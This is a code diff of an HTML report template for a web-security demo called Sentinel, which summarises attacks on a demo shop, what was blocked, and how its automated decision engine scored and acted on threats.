       <div class="noprint" style="display:flex;gap:8px;margin-bottom:14px"><div style="flex:1" class="muted">Generated from the live event log of the current run. Print it to save the PDF.</div><button class="btn small primary" onclick="print()">Save as PDF</button></div>
       <div class="panel pad">
         <div class="faint mono">SENTINEL · LIVE ATTACK REPORT · RUN ${esc(S.run.id)} · ${new Date(S.run.started).toISOString().slice(0, 16).replace('T', ' ')} UTC</div>
-        <h1 style="margin:8px 0 6px;font-size:26px">A coordinated four-stage attack, detected and contained without a human</h1>
+        <h1 style="margin:8px 0 6px;font-size:26px">${order.length - 1} attacks against NovaGear with protection ${S.run.mode === 'monitor' ? 'OFF' : 'ON'}: ${m.compromised ? m.compromised + ' requests breached the shop' : 'no attack breached the shop'}</h1>
         <p style="margin:0">Over ${dur} seconds the demo shop received <b>${fmt(m.total)}</b> requests: <b>${fmt(m.attack)}</b> from attackers and <b>${fmt(m.users)}</b> from real users. Sentinel stopped <b>${fmt(m.stopped)}</b> attack requests (${pct(m.stopped, m.attack)}): ${fmt(m.blocked)} blocked by signatures, ${fmt(m.dropped)} dropped and ${fmt(m.challenged)} challenged because of brain decisions. ${fmt(m.attackReached)} attack requests reached the application and <b>${fmt(m.compromised)}</b> compromised it. <b>${fmt(m.usersBlocked)}</b> of ${fmt(m.users)} real-user requests were blocked. The brain made ${acts.length} decisions${blk ? `; its first block came ${((blk.ts - S.run.started) / 1000).toFixed(1)} s into the run` : ''}, and ${S.alerts.length} alerts reached the SOC head.</p>
       </div>
       <div class="grid g6" style="margin-top:14px">${kpis(m)}</div>
       <div class="panel" style="margin-top:14px"><header><h3>1 · Traffic by verdict, with brain decisions</h3></header><div class="pad">${trafficChart(S.events, S.actions)}${legend}</div></div>
-      <div class="panel" style="margin-top:14px"><header><h3>2 · What the attacker did and what happened to it</h3></header><table class="t"><thead><tr><th>Stage</th><th>Requests sent</th><th class="n">Total</th><th class="n">Blocked inline</th><th class="n">Dropped (brain)</th><th class="n">Challenged (brain)</th><th class="n">Reached app</th><th class="n">Compromised</th></tr></thead><tbody>${rows}</tbody></table><div class="pad faint" style="font-size:11.5px">Requests that Cloudflare's own managed rules answered before they reached Sentinel are not in this table; the event log never sees them.</div></div>
+      <div class="panel" style="margin-top:14px"><header><h3>2 · What the attacker did and what happened to it</h3></header><table class="t"><thead><tr><th>Attack</th><th>What it does</th><th class="n">Total</th><th class="n">Blocked inline</th><th class="n">Dropped (brain)</th><th class="n">Challenged (brain)</th><th class="n">Reached app</th><th class="n">Compromised</th></tr></thead><tbody>${rows}</tbody></table><div class="pad faint" style="font-size:11.5px">Requests that Cloudflare's own managed rules answered before they reached Sentinel are not in this table; the event log never sees them.</div></div>
       <div class="panel" style="margin-top:14px"><header><h3>3 · Timeline</h3></header><table class="t"><tbody>${tl.map(([ts, h]) => `<tr><td class="mono faint" style="white-space:nowrap">+${((ts - S.run.started) / 1000).toFixed(1)} s</td><td>${h}</td></tr>`).join('')}</tbody></table></div>
       <div class="panel" style="margin-top:14px"><header><h3>4 · How the brain decided</h3></header><div class="pad">
         <p style="margin-top:0">Confidence = 1 − Π(1 − pᵢ) over the evidence seen in the last 60 s. The brain blocks a source at 0.90 or more, challenges at 0.70, watchlists at 0.40, and never applies a block wider than one address without a human.</p>
